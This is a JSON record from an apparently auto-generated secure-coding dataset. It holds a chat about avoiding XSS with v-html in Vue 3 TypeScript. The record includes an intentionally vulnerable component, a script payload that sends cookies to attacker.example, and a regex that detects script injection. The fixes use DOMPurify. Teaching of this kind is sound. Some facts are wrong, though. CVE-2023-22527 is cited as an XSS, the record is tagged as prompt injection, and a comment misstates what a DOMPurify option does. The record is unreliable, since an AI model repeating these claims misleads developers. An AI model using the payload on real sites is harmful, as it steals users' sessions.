@@ -1,0 +1,64 @@
+{
+  "id": "v2-upgraded-20260126200447189695",
+  "metadata": {
+    "lang": "typescript",
+    "category": "injection",
+    "subcategory": "xss",
+    "technique": "XSS in Vue 3 TypeScript",
+    "owasp_2021": "A03:2021-Injection",
+    "cwe": "CWE-79",
+    "severity": "CRITICAL",
+    "complexity": "moderate",
+    "created": "2025-12-03",
+    "validated": false,
+    "grounding_tier": "T1",
+    "grounding_source": "CVE-2023-22527",
+    "grounding_source_type": "cve_nvd",
+    "owasp_llm_2025": "LLM01: Prompt Injection",
+    "owasp_2021_original": "A03:2021-Injection",
+    "upgraded_to_v3": "2026-01-26",
+    "id_regenerated": true,
+    "original_id": "xss-000004",
+    "source_dataset": "v2-upgraded"
+  },
+  "context": {
+    "real_world_incident": "Atlassian Confluence XSS in Web UI (CVE-2023-22527)",
+    "impact": "Active exploitation allowed unauthenticated attackers to achieve remote code execution on Confluence Data Center and Server instances; widely targeted in the wild affecting thousands of servers globally",
+    "attack_vector": "User-controllable data was reflected into HTML without proper sanitization, letting attackers inject JavaScript into the rendered page and pivot to full server compromise in some environments.",
+    "business_impact": "Potential full takeover of collaboration servers, data theft of internal documents, credential harvesting via session hijacking, and lateral movement across corporate networks.",
+    "cve": "CVE-2023-22527",
+    "year": 2023
+  },
+  "conversations": [
+    {
+      "turn": 1,
+      "from": "human",
+      "value": "I'm building a Vue 3 app in TypeScript. How do I safely render user-generated HTML without exposing XSS vulnerabilities?"
+    },
+    {
+      "turn": 2,
+      "from": "assistant",
+      "value": "Rendering user-generated HTML in Vue 3 (or any frontend framework) is dangerous if you bypass its escaping protections. Directly binding untrusted HTML with `v-html` (or similar) can lead to stored or reflected XSS.\n\n**VULNERABLE CODE**:\n\n```typescript\n// src/components/CommentItem.vue\n<template>\n  <article class=\"comment-item\">\n    <h3>{{ author }}</h3>\n    <!-- VULNERABLE: directly injecting untrusted HTML -->\n    <div class=\"comment-body\" v-html=\"commentHtml\"></div>\n  </article>\n</template>\n\n<script lang=\"ts\" setup>\nimport { defineProps } from 'vue';\n\ninterface CommentProps {\n  author: string;\n  // Comes from API or other users, not trusted\n  commentHtml: string;\n}\n\nconst props = defineProps<CommentProps>();\n\n// Developer incorrectly assumes backend already sanitized HTML,\n// so they just pass it straight into v-html.\n</script>\n\n<style scoped>\n.comment-item { margin-bottom: 1rem; }\n</style>\n```\n\n**Attack Payload** (comment submitted by attacker):\n```html\n<script>fetch('https://attacker.example/steal?cookie='+encodeURIComponent(document.cookie))</script>\n```\n\n**Why This Is Dangerous**:\n- The `v-html` directive disables Vue's automatic escaping and inserts raw HTML directly into the DOM.\n- Any script or event-handler attributes in the untrusted HTML will execute in the context of your application.\n- Attackers can steal session cookies, perform actions as the victim, or load additional malicious scripts.\n\n**SECURE VERSION**:\n\n```typescript\n// src/utils/htmlSanitizer.ts\nimport DOMPurify from 'dompurify';\n\n// Configure DOMPurify once, with a conservative default policy\nexport function sanitizeHtml(input: string): string {\n  return DOMPurify.sanitize(input, {\n    ALLOWED_TAGS: [\n      'b', 'strong', 'i', 'em', 'u', 'p', 'br', 'ul', 'ol', 'li',\n      'span', 'a', 'code', 'pre'\n    ],\n    ALLOWED_ATTR: ['href', 'title'],\n    ALLOW_DATA_ATTR: false,\n    FORBID_TAGS: ['script', 'style'],\n    FORBID_ATTR: ['onerror', 'onclick', 'onload']\n  });\n}\n\n// src/components/SafeCommentItem.vue\n<template>\n  <article class=\"comment-item\">\n    <h3>{{ author }}</h3>\n    <!-- Safe-ish: only sanitized HTML is ever passed to v-html -->\n    <div\n      class=\"comment-body\"\n      v-html=\"sanitizedHtml\"\n      aria-label=\"User comment content\"\n    ></div>\n  </article>\n</template>\n\n<script lang=\"ts\" setup>\nimport { computed } from 'vue';\nimport { defineProps } from 'vue';\nimport { sanitizeHtml } from '@/utils/htmlSanitizer';\n\ninterface CommentProps {\n  author: string;\n  // Raw input from API/untrusted user source\n  commentHtml: string;\n}\n\nconst props = defineProps<CommentProps>();\n\n// PRIMARY DEFENSE: sanitize before rendering\nconst sanitizedHtml = computed(() => {\n  return sanitizeHtml(props.commentHtml ?? '');\n});\n</script>\n\n<style scoped>\n.comment-item { margin-bottom: 1rem; }\n</style>\n```\n\n**Key Security Controls**:\n- **HTML sanitization before rendering**: `sanitizeHtml` removes dangerous tags and attributes so even if an attacker submits `<script>` or `onerror`, they won't make it into the DOM.\n- **Allow-list based policy**: Only a small, explicit set of tags/attributes are allowed, reducing the chance of missing newly discovered browser quirks or attack vectors.\n- **Separation of concerns and reusability**: Centralizing sanitization in a utility makes it easier to audit, test, and apply consistently across the app, reducing the risk of developers forgetting to sanitize in some components."
+    },
+    {
+      "turn": 3,
+      "from": "human",
+      "value": "What about a rich text editor where users can paste arbitrary content? I still need some formatting, links, and lists. How would you design this safely in a real production Vue 3 + TypeScript app?"
+    },
+    {
+      "turn": 4,
+      "from": "assistant",
+      "value": "In a production Vue 3 + TypeScript app with a rich-text editor, treat user HTML as untrusted at every boundary. Use a strict sanitize-then-render approach, enforce allow-lists, and add logging, monitoring, and security headers so that any XSS attempts are blocked and visible.\n\n**PRODUCTION PATTERN**:\n\n```typescript\n// src/security/sanitizerPolicy.ts\nimport DOMPurify, { Config } from 'dompurify';\n\n// Centralized, testable sanitization policy\nexport const RICH_TEXT_POLICY: Config = {\n  ALLOWED_TAGS: [\n    'b', 'strong', 'i', 'em', 'u', 'p', 'br', 'ul', 'ol', 'li',\n    'span', 'a', 'code', 'pre', 'blockquote', 'h1', 'h2', 'h3'\n  ],\n  ALLOWED_ATTR: ['href', 'title', 'target', 'rel'],\n  ALLOW_DATA_ATTR: false,\n  FORBID_TAGS: ['script', 'style', 'iframe', 'object'],\n  FORBID_ATTR: ['onerror', 'onclick', 'onload'],\n  // Prevent javascript: URLs while still allowing http/https/mailto\n  SAFE_FOR_TEMPLATES: true\n};\n\nexport function sanitizeRichText(html: string): string {\n  return DOMPurify.sanitize(html, RICH_TEXT_POLICY);\n}\n\n// src/services/auditLogger.ts\nexport interface AuditEvent {\n  type: 'XSS_ATTEMPT' | 'CONTENT_CREATED';\n  userId: string | null;\n  ip: string | null;\n  details: string;\n  createdAt: string;\n}\n\nexport class AuditLogger {\n  log(event: AuditEvent): void {\n    // In production, send to centralized logging (e.g. ELK, Datadog)\n    console.info('[AUDIT]', JSON.stringify(event));\n  }\n}\n\n// src/components/RichTextViewer.vue\n<template>\n  <section class=\"rich-text-viewer\">\n    <!-- We only ever render sanitizedHtml -->\n    <div v-html=\"sanitizedHtml\"></div>\n  </section>\n</template>\n\n<script lang=\"ts\" setup>\nimport { computed, watchEffect } from 'vue';\nimport { defineProps } from 'vue';\nimport { sanitizeRichText } from '@/security/sanitizerPolicy';\nimport { AuditLogger } from '@/services/auditLogger';\n\ninterface Props {\n  rawHtml: string; // from backend (stored user content)\n  userId?: string;\n  clientIp?: string;\n}\n\nconst props = defineProps<Props>();\nconst logger = new AuditLogger();\n\nconst sanitizedHtml = computed(() => {\n  return sanitizeRichText(props.rawHtml ?? '');\n});\n\n// DEFENSE-IN-DEPTH: Detect & log suspicious patterns\nwatchEffect(() => {\n  const raw = props.rawHtml || '';\n  if (/onerror\\s*=|<script|javascript:/i.test(raw)) {\n    logger.log({\n      type: 'XSS_ATTEMPT',\n      userId: props.userId ?? null,\n      ip: props.clientIp ?? null,\n      details: 'Suspicious markup detected in rich text content',\n      createdAt: new Date().toISOString()\n    });\n  }\n});\n</script>\n\n<style scoped>\n.rich-text-viewer {\n  word-wrap: break-word;\n}\n</style>\n\n// src/main.ts\nimport { createApp } from 'vue';\nimport App from './App.vue';\n\nconst app = createApp(App);\n\n// Environment-specific configuration\nif (import.meta.env.PROD) {\n  // Recommend security headers via reverse proxy (Nginx, CDN, etc.)\n  // Example (documented for ops):\n  // Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none';\n  // X-Content-Type-Options: nosniff\n  // X-Frame-Options: DENY\n}\n\napp.mount('#app');\n\n// src/middleware/rateLimit.ts (conceptual example for API)\nexport function isRateLimited(ip: string): boolean {\n  // Hook into real rate limiting (Redis, API gateway, etc.)\n  return false;\n}\n\n// Example of backend endpoint (pseudo-TS/Express) that stores rich text\n// but enforces sanitization *server-side* as well.\nimport express, { Request, Response } from 'express';\nimport { sanitizeRichText } from './security/sanitizerPolicy';\nimport { AuditLogger } from './services/auditLogger';\n\nconst api = express.Router();\nconst backendLogger = new AuditLogger();\n\napi.post('/api/posts', express.json(), (req: Request, res: Response) => {\n  const ip = req.ip;\n  if (isRateLimited(ip)) {\n    return res.status(429).json({ error: 'Too many requests' });\n  }\n\n  const { userId, title, bodyHtml } = req.body as {\n    userId: string;\n    title: string;\n    bodyHtml: string;\n  };\n\n  if (typeof bodyHtml !== 'string' || bodyHtml.length > 20000) {\n    return res.status(400).json({ error: 'Invalid content' });\n  }\n\n  try {\n    const sanitized = sanitizeRichText(bodyHtml);\n\n    // Persist only sanitized version\n    // await db.posts.insert({ userId, title, bodyHtml: sanitized });\n\n    backendLogger.log({\n      type: 'CONTENT_CREATED',\n      userId,\n      ip,\n      details: `Post created with length ${sanitized.length}`,\n      createdAt: new Date().toISOString()\n    });\n\n    return res.status(201).json({ success: true });\n  } catch (err) {\n    console.error('Error creating post', err);\n    return res.status(500).json({ error: 'Internal server error' });\n  }\n});\n```\n\n**Defense in Depth Layers**:\n1. **Strict HTML Sanitization (frontend & backend)**:\n   - Frontend: `sanitizeRichText` is applied before any `v-html` render.\n   - Backend: the API also sanitizes `bodyHtml` before storing, ensuring that even if the frontend is bypassed, dangerous content never reaches the database.\n\n2. **Detection & Audit Logging**:\n   - In `RichTextViewer.vue`, a `watchEffect` scans for patterns like `<script`, `onerror=`, or `javascript:` and logs them as `XSS_ATTEMPT` audit events:\n   ```typescript\n   if (/onerror\\s*=|<script|javascript:/i.test(raw)) {\n     logger.log({ type: 'XSS_ATTEMPT', ... });\n   }\n   ```\n   - The backend logs every content creation, making it possible to correlate suspicious content with user accounts and IPs.\n\n3. **Operational Controls (Rate limiting & Security Headers)**:\n   - Rate limiting via `isRateLimited(ip)` helps reduce automated attack attempts.\n   - Documented CSP and other headers (to be enforced at the reverse proxy or CDN) mitigate the impact of any XSS that might slip through, e.g. `Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none';`.\n\n**Additional Protections**:\n- **CSP with nonces or strict-dynamic**: Configure a robust Content Security Policy to restrict where scripts can be loaded from and prevent inline script execution.\n- **Escape in all other contexts**: Outside of `v-html`, rely on Vue's default mustache escaping (`{{ }}`) and never concatenate untrusted data into `innerHTML` manually.\n- **Security testing & monitoring**: Add automated tests for sanitization rules, run SAST/DAST tools specifically for XSS, and configure alerts on unusual spikes in `XSS_ATTEMPT` audit events."
+    }
+  ],
+  "validation": {
+    "syntax_check": "not_tested",
+    "security_review": "not_reviewed",
+    "code_execution": "not_tested",
+    "encoding_check": "not_tested",
+    "duplication_check": "not_tested",
+    "reviewed_by": "automated-generator",
+    "review_date": "2025-12-03",
+    "issues": []
+  }
+}
